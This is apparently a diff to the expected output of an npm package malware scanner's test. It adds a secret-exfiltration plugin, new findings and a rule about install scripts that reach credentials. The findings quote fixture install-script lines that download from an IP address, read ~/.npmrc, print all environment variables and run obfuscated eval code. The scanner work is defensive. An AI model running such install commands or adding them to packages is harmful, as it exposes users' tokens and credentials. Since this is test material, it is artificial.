@@ -75,14 +75,14 @@
         "label": "Plugins",
         "status": "ok",
         "duration_ms": 0,
-        "detail": "7 ran, 0 skipped, 0 failed; 25 findings"
+        "detail": "8 ran, 0 skipped, 0 failed; 27 findings"
       },
       {
         "id": "rules",
         "label": "Rule engine",
         "status": "ok",
         "duration_ms": 0,
-        "detail": "3 fired: install_hook_remote_exec, install_hook_runs_obfuscated_js, encoded_eval_same_file"
+        "detail": "4 fired: install_hook_remote_exec, install_hook_runs_obfuscated_js, install_or_startup_sends_secrets, encoded_eval_same_file"
       },
       {
         "id": "ml",
@@ -166,6 +166,15 @@
       },
       {
         "id": "code-behaviour",
+        "version": "0.1.0",
+        "mandatory": true,
+        "status": "finding",
+        "duration_ms": 0,
+        "error": null,
+        "sha256": null
+      },
+      {
+        "id": "secret-exfiltration",
         "version": "0.1.0",
         "mandatory": true,
         "status": "finding",
@@ -312,7 +321,7 @@
         "at_start": false,
         "counted": true,
         "suppressed_by": null,
-        "explanation": "The code names a credential or shell start-up file. It runs at install time.",
+        "explanation": "The code names a place with credentials, a start-up file or the settings of an AI assistant. It runs at install time.",
         "evidence": [
           {
             "kind": "file",
@@ -400,6 +409,54 @@
       },
       {
         "id": "f8",
+        "plugin_id": "secret-exfiltration",
+        "plugin_version": "0.1.0",
+        "signal_id": "secrets.all_variables",
+        "family": "secrets",
+        "group": "capability",
+        "severity": "high",
+        "confidence": 1.0,
+        "weight": 0.55,
+        "contribution": 0.55,
+        "in_script": true,
+        "at_start": false,
+        "counted": false,
+        "suppressed_by": null,
+        "explanation": "The code gathers all environment variables, which often hold tokens, and can use the network. It runs at install time.",
+        "evidence": [
+          {
+            "kind": "manifest_field",
+            "location": "package/package.json:6",
+            "excerpt": "curl -O http://192.0.2.1/file && cat ~/.npmrc && printenv"
+          }
+        ]
+      },
+      {
+        "id": "f9",
+        "plugin_id": "secret-exfiltration",
+        "plugin_version": "0.1.0",
+        "signal_id": "secrets.credentials",
+        "family": "secrets",
+        "group": "capability",
+        "severity": "high",
+        "confidence": 1.0,
+        "weight": 0.55,
+        "contribution": 0.55,
+        "in_script": true,
+        "at_start": false,
+        "counted": false,
+        "suppressed_by": null,
+        "explanation": "The code names a place where logins or keys are kept (npm), and can use the network. It runs at install time.",
+        "evidence": [
+          {
+            "kind": "manifest_field",
+            "location": "package/package.json:6",
+            "excerpt": "curl -O http://192.0.2.1/file && cat ~/.npmrc && printenv"
+          }
+        ]
+      },
+      {
+        "id": "f10",
         "plugin_id": "install-hooks",
         "plugin_version": "0.1.0",
         "signal_id": "hooks.encoded_payload",
@@ -423,7 +480,7 @@
         ]
       },
       {
-        "id": "f9",
+        "id": "f11",
         "plugin_id": "install-hooks",
         "plugin_version": "0.1.0",
         "signal_id": "hooks.inline_eval",
@@ -447,7 +504,7 @@
         ]
       },
       {
-        "id": "f10",
+        "id": "f12",
         "plugin_id": "install-hooks",
         "plugin_version": "0.1.0",
         "signal_id": "hooks.network_fetch",
@@ -471,7 +528,7 @@
         ]
       },
       {
-        "id": "f11",
+        "id": "f13",
         "plugin_id": "install-hooks",
         "plugin_version": "0.1.0",
         "signal_id": "hooks.reads_secrets",
@@ -495,7 +552,7 @@
         ]
       },
       {
-        "id": "f12",
+        "id": "f14",
         "plugin_id": "install-hooks",
         "plugin_version": "0.1.0",
         "signal_id": "hooks.sensitive_path",
@@ -509,7 +566,7 @@
         "at_start": false,
         "counted": false,
         "suppressed_by": null,
-        "explanation": "An install script names a credential or shell start-up file.",
+        "explanation": "An install script names a place with credentials, a start-up file or the settings of an AI assistant.",
         "evidence": [
           {
             "kind": "manifest_field",
@@ -519,7 +576,7 @@
         ]
       },
       {
-        "id": "f13",
+        "id": "f15",
         "plugin_id": "code-behaviour",
         "plugin_version": "0.1.0",
         "signal_id": "exec.child_process",
@@ -543,7 +600,7 @@
         ]
       },
       {
-        "id": "f14",
+        "id": "f16",
         "plugin_id": "install-hooks",
         "plugin_version": "0.1.0",
         "signal_id": "hooks.runs_js",
@@ -572,7 +629,7 @@
         ]
       },
       {
-        "id": "f15",
+        "id": "f17",
         "plugin_id": "install-hooks",
         "plugin_version": "0.1.0",
         "signal_id": "hooks.runs_script",
@@ -596,7 +653,7 @@
         ]
       },
       {
-        "id": "f16",
+        "id": "f18",
         "plugin_id": "code-behaviour",
         "plugin_version": "0.1.0",
         "signal_id": "net.outbound",
@@ -620,7 +677,7 @@
         ]
       },
       {
-        "id": "f17",
+        "id": "f19",
         "plugin_id": "code-behaviour",
         "plugin_version": "0.1.0",
         "signal_id": "obf.byte_string",
@@ -644,7 +701,7 @@
         ]
       },
       {
-        "id": "f18",
+        "id": "f20",
         "plugin_id": "install-hooks",
         "plugin_version": "0.1.0",
         "signal_id": "hooks.ip_literal",
@@ -668,7 +725,7 @@
         ]
       },
       {
-        "id": "f19",
+        "id": "f21",
         "plugin_id": "install-hooks",
         "plugin_version": "0.1.0",
         "signal_id": "hooks.runs_external",
@@ -692,7 +749,7 @@
         ]
       },
       {
-        "id": "f20",
+        "id": "f22",
         "plugin_id": "code-behaviour",
         "plugin_version": "0.1.0",
         "signal_id": "env.read",
@@ -716,7 +773,7 @@
         ]
       },
       {
-        "id": "f21",
+        "id": "f23",
         "plugin_id": "install-hooks",
         "plugin_version": "0.1.0",
         "signal_id": "hooks.present",
@@ -750,7 +807,7 @@
         ]
       },
       {
-        "id": "f22",
+        "id": "f24",
         "plugin_id": "code-behaviour",
         "plugin_version": "0.1.0",
         "signal_id": "obf.crypto_or_compression",
@@ -774,7 +831,7 @@
         ]
       },
       {
-        "id": "f23",
+        "id": "f25",
         "plugin_id": "code-behaviour",
         "plugin_version": "0.1.0",
         "signal_id": "os.fingerprint",
@@ -798,7 +855,7 @@
         ]
       },
       {
-        "id": "f24",
+        "id": "f26",
         "plugin_id": "code-behaviour",
         "plugin_version": "0.1.0",
         "signal_id": "code.parse_errors",
@@ -822,7 +879,7 @@
         ]
       },
       {
-        "id": "f25",
+        "id": "f27",
         "plugin_id": "code-behaviour",
         "plugin_version": "0.1.0",
         "signal_id": "fs.access",
@@ -879,6 +936,11 @@
           "description": "install-time JavaScript is obfuscated or runs strings as code: package/setup.js"
         },
         {
+          "id": "install_or_startup_sends_secrets",
+          "score": 0.8,
+          "description": "code that runs by itself has secrets at hand and can use the network: package/package.json"
+        },
+        {
           "id": "encoded_eval_same_file",
           "score": 0.6,
           "description": "a file carries an encoded payload and runs strings as code: package/setup.js"
@@ -893,6 +955,7 @@
       "reasons": [
         "rule install_hook_remote_exec: an install script downloads code and runs it",
         "rule install_hook_runs_obfuscated_js: install-time JavaScript is obfuscated or runs strings as code: package/setup.js",
+        "rule install_or_startup_sends_secrets: code that runs by itself has secrets at hand and can use the network: package/package.json",
         "rule encoded_eval_same_file: a file carries an encoded payload and runs strings as code: package/setup.js",
         "obf.identifier_mangling (critical) at package/setup.js:15",
         "hooks.remote_exec (critical) at package/package.json:7",
@@ -937,7 +1000,7 @@
     "           features ok > plugins ok > rules ok > ml disabled > risk ok > policy ok >",
     "           install skipped > audit skipped",
     "",
-    "Findings: 25 (4 counted in the score)",
+    "Findings: 27 (4 counted in the score)",
     "  CRITICAL obf.identifier_mangling  package/setup.js:15  [runs at install]",
     "           The code hides the names it uses, or has names that only obfuscators produce. It runs at install time.",
     "           > const _0x3f2a = (code) => eval(code);",
@@ -948,7 +1011,7 @@
     "           The code runs strings or stored data as code. It runs at install time.",
     "           > const make = (body) => new Function('a', body);",
     "  HIGH     fs.sensitive_path  package/setup.js:10  [runs at install]",
-    "           The code names a credential or shell start-up file. It runs at install time.",
+    "           The code names a place with credentials, a start-up file or the settings of an AI assistant. It runs at install time.",
     "           > const file = '.npmrc';",
     "  HIGH     hooks.runs_unreadable  package/package.json:7  [runs at install; not counted]",
     "           Installing the package runs a file from it that could not be read or followed, so its code may not have been analysed.",
@@ -959,23 +1022,23 @@
     "  HIGH     obf.base64_payload  package/setup.js:12  [runs at install; not counted]",
     "           The code carries an encoded block of text or code. It runs at install time.",
     "           > const payload = 'Y29uc29sZS5sb2coImJvb21zdGFjayBmaXh0dXJlOiBoYXJtbGVzcyIp';",
+    "  HIGH     secrets.all_variables  package/package.json:6  [runs at install; not counted]",
+    "           The code gathers all environment variables, which often hold tokens, and can use the network. It runs at install time.",
+    "           > curl -O http://192.0.2.1/file && cat ~/.npmrc && printenv",
+    "  HIGH     secrets.credentials  package/package.json:6  [runs at install; not counted]",
+    "           The code names a place where logins or keys are kept (npm), and can use the network. It runs at install time.",
+    "           > curl -O http://192.0.2.1/file && cat ~/.npmrc && printenv",
     "  HIGH     hooks.encoded_payload  package/package.json:7  [runs at install; not counted]",
     "           An install script decodes or carries an encoded payload.",
     "           > node payload.dat; node /opt/tool.js; echo aGk= | base64 -d",
-    "  HIGH     hooks.inline_eval  package/package.json:5  [runs at install; not counted]",
-    "           An install script runs inline code (node -e, eval).",
-    "           > node setup.js && sh build.sh && node -e \"require('./setup.js')\"",
-    "  HIGH     hooks.network_fetch  package/package.json:6  [runs at install; not counted]",
-    "           An install script uses a download tool.",
-    "           > curl -O http://192.0.2.1/file && cat ~/.npmrc && printenv",
-    "  ... and 15 more (use --json for all of them)",
+    "  ... and 17 more (use --json for all of them)",
     "",
     "Top reasons:",
     "  - rule install_hook_remote_exec: an install script downloads code and runs it",
     "  - rule install_hook_runs_obfuscated_js: install-time JavaScript is obfuscated or runs strings as code: package/setup.js",
+    "  - rule install_or_startup_sends_secrets: code that runs by itself has secrets at hand and can use the network: package/package.json",
     "  - rule encoded_eval_same_file: a file carries an encoded payload and runs strings as code: package/setup.js",
     "  - obf.identifier_mangling (critical) at package/setup.js:15",
-    "  - hooks.remote_exec (critical) at package/package.json:7",
     "",
     "Limitations:",
     "  - The risk weights and the t1 and t2 thresholds are placeholders that have not been calibrated on labelled data.",
